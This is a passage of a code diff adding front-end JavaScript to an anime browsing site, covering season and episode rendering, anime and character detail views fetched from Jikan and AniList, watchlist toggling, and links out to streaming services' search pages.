+        if (!seen.has(key)) {
+            seen.add(key);
+            links.push(item);
+        }
+    });
+
+    return links;
+}
+
+function buildDetailSeasons(animeInfo, episodeList, displayTitle, posterImg) {
+    const isMovie = (animeInfo.type || '').toLowerCase() === 'movie';
+    const perSeason = 12;
+    const seasons = [];
+
+    if (isMovie) {
+        seasons.push({
+            number: 1,
+            label: 'Feature Film',
+            episodeCount: animeInfo.episodes || 1,
+            startEpisode: 1,
+            endEpisode: animeInfo.episodes || 1,
+            episodes: [{
+                episode: 1,
+                title: displayTitle,
+                image: posterImg
+            }]
+        });
+        return seasons;
+    }
+
+    const normalizedRaw = (episodeList || []).map((ep, idx) => ({
+        episode: Number(ep.episode || idx + 1),
+        title: cleanEpisodeTitle(ep.title || generateEpisodeTitle(displayTitle, idx + 1)),
+        image: getEpisodeImage(ep, posterImg)
+    }));
+
+    const declaredTotal = Number(animeInfo.episodes || 0);
+    const effectiveTotal = Math.max(normalizedRaw.length, declaredTotal);
+
+    if (normalizedRaw.length > 0 && normalizedRaw.length >= declaredTotal) {
+        const totalSeasons = Math.max(1, Math.ceil(normalizedRaw.length / perSeason));
+        for (let s = 1; s <= totalSeasons; s++) {
+            const slice = normalizedRaw.slice((s - 1) * perSeason, s * perSeason);
+            seasons.push({
+                number: s,
+                label: `Season ${s}`,
+                episodeCount: slice.length,
+                startEpisode: slice[0]?.episode || ((s - 1) * perSeason + 1),
+                endEpisode: slice[slice.length - 1]?.episode || (s * perSeason),
+                episodes: slice
+            });
+        }
+        return seasons;
+    }
+
+    const fallbackCount = effectiveTotal > 0 ? Math.min(effectiveTotal, 120) : 12;
+    const totalSeasons = Math.max(1, Math.ceil(fallbackCount / perSeason));
+    for (let s = 1; s <= totalSeasons; s++) {
+        const start = (s - 1) * perSeason + 1;
+        const end = Math.min(s * perSeason, fallbackCount);
+        const eps = [];
+        for (let epNum = start; epNum <= end; epNum++) {
+            const existing = normalizedRaw.find((e) => e.episode === epNum);
+            eps.push(existing || {
+                episode: epNum,
+                title: generateEpisodeTitle(displayTitle, epNum),
+                image: posterImg
+            });
+        }
+        seasons.push({
+            number: s,
+            label: `Season ${s}`,
+            episodeCount: eps.length,
+            startEpisode: start,
+            endEpisode: end,
+            episodes: eps
+        });
+    }
+    return seasons;
+}
+
+function selectDetailSeason(seasonNumber) {
+    const season = currentDetailSeasons.find((s) => Number(s.number) === Number(seasonNumber)) || currentDetailSeasons[0];
+    if (!season) return;
+
+    document.querySelectorAll('.season-nav-btn').forEach((btn) => {
+        const isActive = Number(btn.getAttribute('data-season')) === Number(season.number);
+        btn.classList.toggle('active', isActive);
+        if (!isActive) {
+            btn.classList.add('bg-white', 'dark:bg-cardBg', 'text-zinc-700', 'dark:text-zinc-300');
+        } else {
+            btn.classList.remove('bg-white', 'dark:bg-cardBg', 'text-zinc-700', 'dark:text-zinc-300');
+        }
+    });
+
+    const container = document.getElementById('detailSeasonEpisodes');
+    if (!container) return;
+
+    container.innerHTML = `
+        <div class="flex flex-wrap items-center justify-between gap-2 pb-3 mb-3 border-b border-zinc-200 dark:border-zinc-800">
+            <div>
+                <h3 class="font-display text-lg font-bold text-zinc-900 dark:text-white">${escapeHtml(season.label)}</h3>
+                <p class="text-xs font-mono text-zinc-500 dark:text-zinc-400 tabular-nums">
+                    ${season.episodeCount === 1 && season.label === 'Feature Film'
+                        ? 'Full length movie'
+                        : `Episodes ${season.startEpisode}–${season.endEpisode} (${season.episodeCount} episodes)`}
+                </p>
+            </div>
+        </div>
+        <div class="grid sm:grid-cols-2 gap-3 max-h-[420px] overflow-y-auto pr-1">
+            ${season.episodes.map((ep) => `
+                <div class="episode-item bg-zinc-50 dark:bg-zinc-900/70">
+                    <div class="relative w-16 h-12 rounded-lg overflow-hidden shrink-0 bg-zinc-800">
+                        <img src="${escapeHtml(ep.image || currentDetailPoster)}"
+                             alt="Episode ${ep.episode}"
+                             referrerpolicy="no-referrer"
+                             onerror="this.src='${escapeHtml(currentDetailPoster)}'"
+                             class="w-full h-full object-cover">
+                    </div>
+                    <div class="flex-1 min-w-0">
+                        <p class="text-[11px] font-mono text-brand font-semibold tabular-nums">Episode ${ep.episode}</p>
+                        <p class="text-xs sm:text-sm font-semibold text-zinc-900 dark:text-white truncate">${escapeHtml(ep.title)}</p>
+                    </div>
+                    <a href="${escapeHtml(currentDetailPrimaryStream)}"
+                       target="_blank" rel="noopener noreferrer"
+                       title="Watch on streaming site"
+                       class="px-3 py-1.5 rounded-lg bg-brand/10 hover:bg-brand text-brand hover:text-white text-xs font-semibold shrink-0 transition-colors">
+                        Stream
+                    </a>
+                </div>
+            `).join('')}
+        </div>
+    `;
+}
+
+async function openInfoPage(animeId, title) {
+    const overlay = document.getElementById('infoPageOverlay');
+    const overlayTitle = document.getElementById('infoOverlayTitle');
+    const content = document.getElementById('infoPageContent');
+    if (!overlay || !content) return;
+
+    window.history.pushState({ page: 'info', animeId, from: 'frontier' }, '', `#info-${animeId}`);
+    if (overlayTitle) overlayTitle.textContent = title || 'Anime Details';
+
+    overlay.classList.remove('hidden');
+    overlay.scrollTop = 0;
+    document.body.classList.add('modal-open');
+    content.innerHTML = `
+        <div class="py-24 text-center">
+            <div class="inline-block animate-spin rounded-full h-10 w-10 border-2 border-brand border-t-transparent mb-3"></div>
+            <p class="text-zinc-500 dark:text-zinc-400 text-sm font-medium">Loading anime details...</p>
+        </div>
+    `;
+
+    try {
+        const animeInfo = await fetchAnimeDetails(animeId);
+        const [characters, episodeList] = await Promise.all([
+            fetchAnimeCharacters(animeId).catch(() => []),
+            fetchAnimeEpisodes(animeId).catch(() => [])
+        ]);
+        currentInfoCharacters = characters || [];
+
+        const displayTitle = getEnglishTitle(animeInfo) || title || 'Anime';
+        if (overlayTitle) overlayTitle.textContent = displayTitle;
+        const posterImg = animeInfo.images?.jpg?.large_image_url || getFallbackPosterSvg(displayTitle);
+        const membersText = animeInfo.members
+            ? (animeInfo.members >= 1000000 ? `${(animeInfo.members / 1000000).toFixed(1)}M` : `${Math.round(animeInfo.members / 1000)}K`)
+            : 'N/A';
+        const genreLine = (animeInfo.genres || []).map((g) => g.name).join(' · ');
+        const isInWatchlist = watchlist.some((w) => Number(w.id) === Number(animeId));
+
+        const streamingLinks = getStreamingLinksForAnime(animeInfo, displayTitle, animeId);
+        const seasons = buildDetailSeasons(animeInfo, episodeList, displayTitle, posterImg);
+        const isMovie = (animeInfo.type || '').toLowerCase() === 'movie';
+        const totalEpisodesCount = animeInfo.episodes || episodeList.length || seasons.reduce((sum, s) => sum + s.episodeCount, 0);
+
+        currentDetailSeasons = seasons;
+        currentDetailAnimeId = animeId;
+        currentDetailAnimeTitle = displayTitle;
+        currentDetailPoster = posterImg;
+        currentDetailPrimaryStream = streamingLinks[0]?.url || `https://www.crunchyroll.com/search?q=${encodeURIComponent(displayTitle)}`;
+
+        recordWatchHistory({ id: animeId, title: displayTitle, img: posterImg, action: 'Viewed Details' });
+
+        content.innerHTML = `
+            <div class="space-y-12">
+                <div class="grid md:grid-cols-12 gap-8 md:gap-10 items-start">
+                    <div class="md:col-span-4 lg:col-span-3">
+                        <img src="${escapeHtml(posterImg)}"
+                             alt="${escapeHtml(displayTitle)}"
+                             referrerpolicy="no-referrer"
+                             onerror="this.src='${getFallbackPosterSvg(displayTitle)}'"
+                             class="w-full max-w-[260px] mx-auto md:max-w-none aspect-[2/3] object-cover rounded-2xl border border-zinc-200 dark:border-zinc-800 shadow-lg bg-zinc-900">
+                    </div>
+
+                    <div class="md:col-span-8 lg:col-span-9 space-y-5">
+                        <div>
+                            <div class="flex flex-wrap items-center gap-x-2.5 gap-y-1 text-xs font-mono text-zinc-500 dark:text-zinc-400 mb-2">
+                                <span class="text-brand font-semibold">${escapeHtml(animeInfo.type || 'TV')}</span>
+                                <span aria-hidden="true">·</span>
+                                <span class="tabular-nums">${isMovie ? '1 Movie' : `${seasons.length} ${seasons.length === 1 ? 'Season' : 'Seasons'}`}</span>
+                                <span aria-hidden="true">·</span>
+                                <span class="tabular-nums">${escapeHtml(String(totalEpisodesCount || '?'))} ${totalEpisodesCount === 1 ? 'Episode' : 'Episodes'}</span>
+                                <span aria-hidden="true">·</span>
+                                <span>${escapeHtml(animeInfo.status || 'Unknown')}</span>
+                                ${animeInfo.year ? `<span aria-hidden="true">·</span><span class="tabular-nums">${escapeHtml(String(animeInfo.year))}</span>` : ''}
+                            </div>
+                            <h1 class="font-display text-3xl sm:text-5xl font-extrabold tracking-tight text-zinc-900 dark:text-white leading-tight">
+                                ${escapeHtml(displayTitle)}
+                            </h1>
+                            ${genreLine ? `<p class="text-xs sm:text-sm text-zinc-500 dark:text-zinc-400 mt-2">${escapeHtml(genreLine)}</p>` : ''}
+                        </div>
+
+                        <p class="text-sm sm:text-base text-zinc-700 dark:text-zinc-300 leading-relaxed whitespace-pre-line max-w-3xl">
+                            ${escapeHtml(animeInfo.synopsis || 'No synopsis available.')}
+                        </p>
+
+                        <div class="flex flex-wrap gap-3 pt-2">
+                            <button onclick="playTrailer('${escapeAttrArg(displayTitle)}', ${Number(animeId)})"
+                                    class="h-11 px-6 rounded-xl bg-brand hover:bg-[#e53e20] text-white font-semibold text-sm inline-flex items-center gap-2 transition-colors">
+                                <i class="fas fa-play text-xs"></i> Watch Trailer
+                            </button>
+                            <a href="#detailStreamingSection"
+                               onclick="event.preventDefault(); document.getElementById('detailStreamingSection')?.scrollIntoView({ behavior: 'smooth', block: 'start' });"
+                               class="h-11 px-5 rounded-xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800 text-zinc-900 dark:text-white hover:border-brand font-semibold text-sm inline-flex items-center gap-2 transition-colors">
+                                <i class="fas fa-tv text-xs text-brand"></i> Stream Websites
+                            </a>
+                            <button id="infoWatchlistToggle" onclick="handleInfoWatchlistToggle(${Number(animeId)}, '${escapeAttrArg(displayTitle)}', '${escapeAttrArg(posterImg)}')"
+                                    class="h-11 px-5 rounded-xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800 text-zinc-900 dark:text-white hover:border-brand font-semibold text-sm inline-flex items-center gap-2 transition-colors">
+                                <i class="fas ${isInWatchlist ? 'fa-check text-emerald-500' : 'fa-bookmark'} text-xs"></i>
+                                <span>${isInWatchlist ? 'In Watchlist' : 'Add to Watchlist'}</span>
+                            </button>
+                        </div>
+
+                        <div class="grid grid-cols-2 sm:grid-cols-4 gap-3 pt-4 border-t border-zinc-200 dark:border-zinc-800">
+                            <div class="p-3.5 rounded-xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800">
+                                <p class="text-[11px] font-mono text-zinc-500 dark:text-zinc-400 uppercase">Score</p>
+                                <p class="font-mono tabular-nums text-xl font-bold text-amber-500 mt-0.5">${animeInfo.score ? Number(animeInfo.score).toFixed(1) : 'N/A'}</p>
+                            </div>
+                            <div class="p-3.5 rounded-xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800">
+                                <p class="text-[11px] font-mono text-zinc-500 dark:text-zinc-400 uppercase">Seasons</p>
+                                <p class="font-mono tabular-nums text-xl font-bold text-zinc-900 dark:text-white mt-0.5">${isMovie ? 'Movie' : seasons.length}</p>
+                            </div>
+                            <div class="p-3.5 rounded-xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800">
+                                <p class="text-[11px] font-mono text-zinc-500 dark:text-zinc-400 uppercase">Episodes</p>
+                                <p class="font-mono tabular-nums text-xl font-bold text-zinc-900 dark:text-white mt-0.5">${escapeHtml(String(totalEpisodesCount || 'N/A'))}</p>
+                            </div>
+                            <div class="p-3.5 rounded-xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800">
+                                <p class="text-[11px] font-mono text-zinc-500 dark:text-zinc-400 uppercase">Rank · Members</p>
+                                <p class="font-mono tabular-nums text-lg font-bold text-zinc-900 dark:text-white mt-0.5 truncate">${animeInfo.rank ? `#${animeInfo.rank}` : 'N/A'} · ${escapeHtml(membersText)}</p>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- STREAMING ANIME WEBSITES -->
+                <div id="detailStreamingSection">
+                    <div class="flex flex-wrap items-baseline justify-between gap-3 mb-4">
+                        <h2 class="font-display text-2xl font-bold text-zinc-900 dark:text-white">Where to Stream</h2>
+                        <span class="text-xs font-mono text-zinc-500 dark:text-zinc-400">Official anime streaming websites</span>
+                    </div>
+                    <div class="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-3 gap-3">
+                        ${streamingLinks.map((site) => `
+                            <a href="${escapeHtml(site.url)}"
+                               target="_blank" rel="noopener noreferrer"
+                               class="group p-4 rounded-2xl bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800 hover:border-brand flex items-center justify-between gap-3 transition-colors">
+                                <div class="flex items-center gap-3 min-w-0">
+                                    <span class="w-10 h-10 rounded-xl bg-zinc-100 dark:bg-zinc-900 border border-zinc-200 dark:border-zinc-800 flex items-center justify-center shrink-0">
+                                        <i class="${escapeHtml(site.icon)} ${escapeHtml(site.color)} text-sm"></i>
+                                    </span>
+                                    <div class="min-w-0">
+                                        <p class="font-semibold text-sm text-zinc-900 dark:text-white group-hover:text-brand truncate transition-colors">${escapeHtml(site.name)}</p>
+                                        <p class="text-[11px] font-mono text-zinc-500 dark:text-zinc-400 truncate">${escapeHtml(site.badge)}</p>
+                                    </div>
+                                </div>
+                                <i class="fas fa-external-link-alt text-xs text-zinc-400 group-hover:text-brand shrink-0 transition-colors"></i>
+                            </a>
+                        `).join('')}
+                    </div>
+                </div>
+
+                <!-- SEASONS & EPISODES RIGHT INSIDE DETAILS PAGE -->
+                <div>
+                    <div class="flex flex-wrap items-baseline justify-between gap-3 mb-4">
+                        <h2 class="font-display text-2xl font-bold text-zinc-900 dark:text-white">Seasons &amp; Episodes</h2>
+                        <span class="text-xs font-mono text-zinc-500 dark:text-zinc-400 tabular-nums">
+                            ${isMovie ? 'Feature Film' : `${seasons.length} ${seasons.length === 1 ? 'Season' : 'Seasons'}`} · ${escapeHtml(String(totalEpisodesCount || '?'))} Episodes${animeInfo.duration && animeInfo.duration !== 'N/A' ? ` · ${escapeHtml(animeInfo.duration)}` : ''}
+                        </span>
+                    </div>
+
+                    <div class="flex flex-wrap gap-2 mb-4">
+                        ${seasons.map((season, idx) => `
+                            <button type="button"
+                                    onclick="selectDetailSeason(${season.number})"
+                                    data-season="${season.number}"
+                                    class="season-nav-btn px-4 py-2 rounded-xl border border-zinc-200 dark:border-zinc-800 text-xs font-semibold transition-colors whitespace-nowrap ${idx === 0 ? 'active' : 'bg-white dark:bg-cardBg text-zinc-700 dark:text-zinc-300 hover:border-brand'}">
+                                ${escapeHtml(season.label)} · ${season.episodeCount} ${season.episodeCount === 1 ? 'ep' : 'eps'}
+                            </button>
+                        `).join('')}
+                    </div>
+
+                    <div id="detailSeasonEpisodes" class="bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800 rounded-2xl p-4 sm:p-5"></div>
+                </div>
+
+                <div>
+                    <div class="flex items-baseline justify-between gap-4 mb-4">
+                        <h2 class="font-display text-2xl font-bold text-zinc-900 dark:text-white">Characters &amp; Voice Cast</h2>
+                        ${characters.length > 0 ? `<span class="text-xs font-mono text-zinc-500 dark:text-zinc-400">Tap a character for full bio</span>` : ''}
+                    </div>
+                    ${characters.length > 0 ? `
+                        <div class="grid grid-cols-2 sm:grid-cols-3 md:grid-cols-4 lg:grid-cols-6 gap-4">
+                            ${characters.slice(0, 12).map((char, idx) => {
+                                const charName = char.character?.name || 'Character';
+                                const charImg = char.character?.images?.jpg?.image_url || getFallbackPosterSvg(charName);
+                                const jpVa = (char.voice_actors || []).find((v) => v.language === 'Japanese') || char.voice_actors?.[0];
+                                const vaName = jpVa?.person?.name || '';
+                                return `
+                                    <button type="button" onclick="openCharacterDetail(${idx})"
+                                            class="group text-left bg-white dark:bg-cardBg border border-zinc-200 dark:border-zinc-800 hover:border-brand rounded-2xl overflow-hidden transition-colors">
+                                        <div class="aspect-[3/4] bg-zinc-900 overflow-hidden">
+                                            <img src="${escapeHtml(charImg)}"
+                                                 alt="${escapeHtml(charName)}"
+                                                 referrerpolicy="no-referrer"
+                                                 onerror="this.src='${getFallbackPosterSvg(charName)}'"
+                                                 class="w-full h-full object-cover group-hover:scale-105 transition-transform duration-300">
+                                        </div>
+                                        <div class="p-3 space-y-0.5">
+                                            <h4 class="font-semibold text-xs text-zinc-900 dark:text-white group-hover:text-brand truncate transition-colors">${escapeHtml(charName)}</h4>
+                                            <p class="text-[11px] font-mono text-brand truncate">${escapeHtml(char.role || 'Cast')}</p>
+                                            ${vaName ? `<p class="text-[11px] text-zinc-500 dark:text-zinc-400 truncate">VA: ${escapeHtml(vaName)}</p>` : ''}
+                                        </div>
+                                    </button>
+                                `;
+                            }).join('')}
+                        </div>
+                    ` : '<p class="text-sm text-zinc-500 dark:text-zinc-400">Character details are not listed for this title.</p>'}
+                </div>
+            </div>
+        `;
+
+        selectDetailSeason(seasons[0]?.number || 1);
+    } catch {
+        content.innerHTML = `
+            <div class="text-center py-20 bg-white dark:bg-cardBg rounded-2xl border border-zinc-200 dark:border-zinc-800">
+                <i class="fas fa-exclamation-triangle text-3xl text-brand mb-3"></i>
+                <p class="text-zinc-900 dark:text-white font-semibold mb-1">Failed to load anime details</p>
+                <p class="text-zinc-500 dark:text-zinc-400 text-sm mb-5">Please check your connection and try again.</p>
+                <button onclick="openInfoPage(${Number(animeId)}, '${escapeAttrArg(title)}')"
+                        class="px-5 py-2.5 bg-brand text-white rounded-xl text-sm font-semibold">
+                    Try Again
+                </button>
+            </div>
+        `;
+    }
+}
+
+let currentInfoCharacters = [];
+
+async function openCharacterDetail(index) {
+    const entry = currentInfoCharacters[index];
+    const modal = document.getElementById('characterDetailModal');
+    const content = document.getElementById('characterDetailContent');
+    if (!entry || !modal || !content) return;
+
+    const charObj = entry.character || {};
+    const charName = charObj.name || 'Character';
+    const charImg = charObj.images?.jpg?.image_url || getFallbackPosterSvg(charName);
+    const jpVa = (entry.voice_actors || []).find((v) => v.language === 'Japanese') || entry.voice_actors?.[0];
+
+    const renderCharacterModal = (details) => {
+        const metaStats = [
+            details.age ? { label: 'Age', value: details.age } : null,
+            details.gender ? { label: 'Gender', value: details.gender } : null,
+            details.favorites ? { label: 'Favorites', value: Number(details.favorites).toLocaleString() } : null
+        ].filter(Boolean);
+
+        content.innerHTML = `
+            <div class="space-y-6 pr-2">
+                <div class="flex flex-col sm:flex-row gap-5 items-start">
+                    <img src="${escapeHtml(charImg)}"
+                         alt="${escapeHtml(charName)}"
+                         referrerpolicy="no-referrer"
+                         onerror="this.src='${getFallbackPosterSvg(charName)}'"
+                         class="w-28 sm:w-32 aspect-[3/4] object-cover rounded-2xl border border-zinc-200 dark:border-zinc-800 shrink-0 bg-zinc-900">
+                    <div class="flex-1 min-w-0 pr-8">
+                        <p class="text-xs font-mono text-brand uppercase tracking-wider mb-1">${escapeHtml(entry.role || 'Character')}</p>
+                        <h3 class="font-display text-2xl sm:text-3xl font-extrabold text-zinc-900 dark:text-white leading-tight break-words">${escapeHtml(charName)}</h3>
+                        ${details.name_kanji ? `<p class="text-sm text-zinc-500 dark:text-zinc-400 mt-0.5">${escapeHtml(details.name_kanji)}</p>` : ''}
+                        ${metaStats.length > 0 ? `
+                            <div class="flex flex-wrap gap-2 mt-4">
+                                ${metaStats.map((stat) => `
+                                    <div class="px-3 py-1.5 rounded-xl bg-zinc-50 dark:bg-zinc-900 border border-zinc-200 dark:border-zinc-800">
+                                        <span class="text-[10px] font-mono uppercase text-zinc-500 dark:text-zinc-400 block">${escapeHtml(stat.label)}</span>
+                                        <span class="text-xs font-semibold text-zinc-900 dark:text-white font-mono tabular-nums">${escapeHtml(String(stat.value))}</span>
+                                    </div>
+                                `).join('')}
+                            </div>
+                        ` : ''}
+                    </div>
+                </div>
+
+                <div>
+                    <h4 class="text-xs font-mono uppercase tracking-wider text-zinc-500 dark:text-zinc-400 mb-2">Character Bio</h4>
+                    <p class="text-sm text-zinc-700 dark:text-zinc-300 leading-relaxed whitespace-pre-line">
+                        ${escapeHtml(details.about || 'Loading character biography...')}
+                    </p>
+                </div>
+
+                ${jpVa?.person?.name ? `
+                    <div class="pt-4 border-t border-zinc-200 dark:border-zinc-800">
+                        <h4 class="text-xs font-mono uppercase tracking-wider text-zinc-500 dark:text-zinc-400 mb-3">Japanese Voice Actor</h4>
+                        <div class="flex items-center gap-3 p-3 rounded-2xl bg-zinc-50 dark:bg-zinc-900/70 border border-zinc-200 dark:border-zinc-800">
+                            ${jpVa.person.images?.jpg?.image_url ? `
+                                <img src="${escapeHtml(jpVa.person.images.jpg.image_url)}"
+                                     alt="${escapeHtml(jpVa.person.name)}"
+                                     referrerpolicy="no-referrer"
+                                     class="w-12 h-12 rounded-xl object-cover bg-zinc-800 shrink-0">
+                            ` : ''}
+                            <div class="min-w-0">
+                                <p class="font-semibold text-sm text-zinc-900 dark:text-white truncate">${escapeHtml(jpVa.person.name)}</p>
+                                <p class="text-xs text-zinc-500 dark:text-zinc-400">${escapeHtml(jpVa.language || 'Japanese')}</p>
+                            </div>
+                        </div>
+                    </div>
+                ` : ''}
+            </div>
+        `;
+    };
+
+    renderCharacterModal({
+        name_kanji: charObj.name_kanji || '',
+        age: charObj.age || '',
+        gender: charObj.gender || '',
+        favorites: charObj.favorites || 0,
+        about: charObj.about || ''
+    });
+
+    modal.classList.remove('hidden');
+    syncBodyScrollLock();
+
+    if (!charObj.about) {
+        try {
+            let enriched = null;
+            if (charObj.mal_id) {
+                try {
+                    const jikanChar = await fetchJikanJson(`/characters/${Number(charObj.mal_id)}/full`);
+                    if (jikanChar?.data) {
+                        enriched = {
+                            name_kanji: jikanChar.data.name_kanji || charObj.name_kanji || '',
+                            favorites: jikanChar.data.favorites || 0,
+                            about: cleanCharacterDescription(jikanChar.data.about || '')
+                        };
+                    }
+                } catch { /* fallback to AniList */ }
+            }
+            if (!enriched?.about) {
+                const query = charObj.anilist_id
+                    ? `query($id: Int) { Character(id: $id) { name { native } description(asHtml: false) gender age favourites } }`
+                    : `query($search: String) { Character(search: $search) { name { native } description(asHtml: false) gender age favourites } }`;
+                const variables = charObj.anilist_id ? { id: Number(charObj.anilist_id) } : { search: charName };
+                const d = await fetchAniList(query, variables);
+                if (d?.Character) {
+                    enriched = {
+                        name_kanji: d.Character.name?.native || charObj.name_kanji || '',
+                        age: d.Character.age || '',
+                        gender: d.Character.gender || '',
+                        favorites: d.Character.favourites || 0,
+                        about: cleanCharacterDescription(d.Character.description || '')
+                    };
+                }
+            }
+            if (enriched) {
+                Object.assign(charObj, enriched);
+                if (!modal.classList.contains('hidden')) {
+                    renderCharacterModal({
+                        ...enriched,
+                        about: enriched.about || 'No character biography available.'
+                    });
+                }
+            } else if (!modal.classList.contains('hidden')) {
+                renderCharacterModal({
+                    name_kanji: charObj.name_kanji || '',
+                    about: 'No character biography available.'
+                });
+            }
+        } catch {
+            if (!modal.classList.contains('hidden')) {
+                renderCharacterModal({
+                    name_kanji: charObj.name_kanji || '',
+                    about: 'No character biography available.'
+                });
+            }
+        }
+    }
+}
+
+function closeCharacterDetail() {
+    document.getElementById('characterDetailModal')?.classList.add('hidden');
+    syncBodyScrollLock();
+}
+
+function handleInfoWatchlistToggle(id, title, img) {
+    const added = toggleWatchlist({ id, title, img, type: 'anime' });
+    const btn = document.getElementById('infoWatchlistToggle');
+    if (btn) {
+        btn.innerHTML = `
+            <i class="fas ${added ? 'fa-check text-emerald-500' : 'fa-bookmark'} text-xs"></i>
+            <span>${added ? 'In Watchlist' : 'Add to Watchlist'}</span>
+        `;
+    }
+}
+
+function closeInfoPage() {
+    const overlay = document.getElementById('infoPageOverlay');
+    if (overlay) overlay.classList.add('hidden');
+    if (window.location.hash.includes('info-') || window.location.hash.includes('episodes-')) {
+        window.history.replaceState({ page: 'frontier_main' }, '', window.location.pathname);
+    }
+    syncBodyScrollLock();
+}
+
+// ==================== SELECTOR MODAL FUNCTIONS ====================
+
+function openAnimeSelector(animeId, title, image) {
+    const modal = document.getElementById('selectorModal');
+    const modalContent = document.getElementById('modalContent');
+    if (!modal || !modalContent) return;
+
+    const safeImg = image || getFallbackPosterSvg(title);
+    document.getElementById('modalTitle').textContent = title;
+    document.getElementById('seasonLinks').innerHTML = `
+        <div class="flex items-center gap-4 p-3 rounded-2xl bg-zinc-50 dark:bg-zinc-900/70 border border-zinc-200 dark:border-zinc-800">
+            <img src="${escapeHtml(safeImg)}" alt="${escapeHtml(title)}" referrerpolicy="no-referrer"
+                 onerror="this.src='${getFallbackPosterSvg(title)}'"
+                 class="w-16 h-24 object-cover rounded-xl shrink-0 bg-zinc-800">
+            <div class="flex-1 min-w-0">
+                <p class="text-xs font-mono text-zinc-500 dark:text-zinc-400">Loading series info...</p>
+            </div>
+        </div>
+    `;
+
+    fetchAnimeDetails(animeId)
+        .then((anime) => {
+            const genres = (anime.genres || []).slice(0, 3).map((g) => g.name).join(' · ');
+            const displayTitle = getEnglishTitle(anime) || title;
+            const metaParts = [
+                anime.type || 'TV',
+                anime.episodes ? `${anime.episodes} episodes` : null,
+                anime.score ? `★ ${Number(anime.score).toFixed(1)}` : null
+            ].filter(Boolean).join(' · ');
+
+            document.getElementById('seasonLinks').innerHTML = `
+                <div class="flex items-start gap-4 p-4 rounded-2xl bg-zinc-50 dark:bg-zinc-900/70 border border-zinc-200 dark:border-zinc-800">
+                    <img src="${escapeHtml(safeImg)}" alt="${escapeHtml(displayTitle)}" referrerpolicy="no-referrer"
+                         onerror="this.src='${getFallbackPosterSvg(displayTitle)}'"
+                         class="w-16 h-24 object-cover rounded-xl shrink-0 bg-zinc-800">
+                    <div class="flex-1 min-w-0 space-y-2">
+                        <p class="text-xs font-mono text-zinc-500 dark:text-zinc-400 tabular-nums">${escapeHtml(metaParts)}</p>
+                        ${genres ? `<p class="text-xs text-zinc-600 dark:text-zinc-300">${escapeHtml(genres)}</p>` : ''}
+                        <button onclick="openAnimeDetails(${Number(animeId)}, '${escapeAttrArg(displayTitle)}')"
+                                class="w-full py-2 px-3 rounded-lg bg-zinc-200/80 dark:bg-zinc-800 hover:bg-brand hover:text-white text-zinc-900 dark:text-white text-xs font-semibold flex items-center justify-between transition-colors">
+                            <span>View Full Details</span>
+                            <i class="fas fa-chevron-right text-[10px]"></i>
+                        </button>
+                    </div>
+                </div>
+            `;
+        })
+        .catch(() => {
+            document.getElementById('seasonLinks').innerHTML = `
+                <div class="flex items-center gap-4 p-4 rounded-2xl bg-zinc-50 dark:bg-zinc-900/70 border border-zinc-200 dark:border-zinc-800">
+                    <img src="${escapeHtml(safeImg)}" alt="${escapeHtml(title)}" referrerpolicy="no-referrer"
+                         onerror="this.src='${getFallbackPosterSvg(title)}'"
+                         class="w-16 h-24 object-cover rounded-xl shrink-0 bg-zinc-800">
+                    <div class="flex-1 min-w-0">
+                        <button onclick="openAnimeDetails(${Number(animeId)}, '${escapeAttrArg(title)}')"
+                                class="w-full py-2.5 px-3 rounded-lg bg-brand text-white text-xs font-semibold">
+                            Open Full Details
+                        </button>
+                    </div>
+                </div>
+            `;
+        });
+
+    setupButtons(title, safeImg, `https://myanimelist.net/anime/${animeId}`, animeId);
+
+    modal.classList.remove('hidden');
+    document.body.classList.add('modal-open');
+    setTimeout(() => {
+        modalContent.classList.remove('scale-95', 'opacity-0');
+    }, 15);
+}
+
+function setupButtons(title, img, malUrl, animeId = null) {
+    const q = encodeURIComponent(title);
+    const isInWatchlist = watchlist.some((item) => Number(item.id) === Number(animeId));
+
+    document.getElementById('modalTrailerBtn').onclick = () => {
+        closeSelector();
+        setTimeout(() => playTrailer(title, animeId), 180);
+    };
+
+    const watchlistBtn = document.getElementById('modalWatchlistBtn');
+    const renderWatchlistLabel = (added) => {
+        watchlistBtn.innerHTML = `<i class="fas ${added ? 'fa-check text-emerald-500' : 'fa-bookmark'}"></i> ${added ? 'Saved' : 'Watchlist'}`;
+    };
+    renderWatchlistLabel(isInWatchlist);
+
+    watchlistBtn.onclick = () => {
+        const wasAdded = toggleWatchlist({
+            title,
+            img,
+            id: animeId || Date.now(),
+            type: 'anime'
+        });
+        renderWatchlistLabel(wasAdded);
+    };
+
+    document.getElementById('modalInfoBtn').onclick = () => {
+        closeSelector();
+        setTimeout(() => openInfoPage(animeId, title), 180);
+    };
+
+    document.getElementById('btnCR').onclick = () => window.open(`https://www.crunchyroll.com/search?q=${q}`, '_blank', 'noopener');
+    document.getElementById('btnNF').onclick = () => window.open(`https://www.netflix.com/search?q=${q}`, '_blank', 'noopener');
+    document.getElementById('btnPV').onclick = () => window.open(`https://www.amazon.com/s?k=${q}&i=instant-video`, '_blank', 'noopener');
+    document.getElementById('btnHU').onclick = () => window.open(`https://www.hulu.com/search?q=${q}`, '_blank', 'noopener');
+    document.getElementById('btnMAL').onclick = () => window.open(malUrl, '_blank', 'noopener');
+}
+
+function closeSelector() {
+    const modal = document.getElementById('selectorModal');
+    const modalContent = document.getElementById('modalContent');
+    if (!modal || modal.classList.contains('hidden')) return;
+    if (modalContent) modalContent.classList.add('scale-95', 'opacity-0');
+    setTimeout(() => {
+        modal.classList.add('hidden');
+        syncBodyScrollLock();
+    }, 180);
+}
+
+// ==================== INTEGRATED SEARCH OVERLAY ====================
+
+let searchTimer = null;
+
+function openSearch() {
+    const overlay = document.getElementById('searchOverlay');
+    const input = document.getElementById('animeSearch');
+    if (!overlay) return;
+    overlay.classList.remove('hidden');
+    document.body.classList.add('modal-open');
+    setTimeout(() => input?.focus(), 60);
+}
+
+function closeSearch() {
+    const overlay = document.getElementById('searchOverlay');
+    if (!overlay) return;
+    overlay.classList.add('hidden');
+    syncBodyScrollLock();
+}
+
